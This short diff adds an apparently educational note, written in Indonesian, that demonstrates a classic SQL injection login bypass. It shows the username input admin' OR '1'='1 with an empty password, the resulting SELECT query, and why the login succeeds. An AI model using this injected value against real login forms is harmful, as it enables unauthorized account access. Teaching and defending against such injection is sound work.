@@ -1,0 +1,9 @@
+-- Input berikut dimasukkan pada form login ---
+Username: admin' OR '1'='1
+Password: (kosong)
+-------------------------------------------------
+
+Query yang terbentuk:
+SELECT * FROM users WHERE username='admin' OR '1'='1' AND password=''
+
+Karena '1'='1' selalu TRUE, login akan berhasil tanpa password!
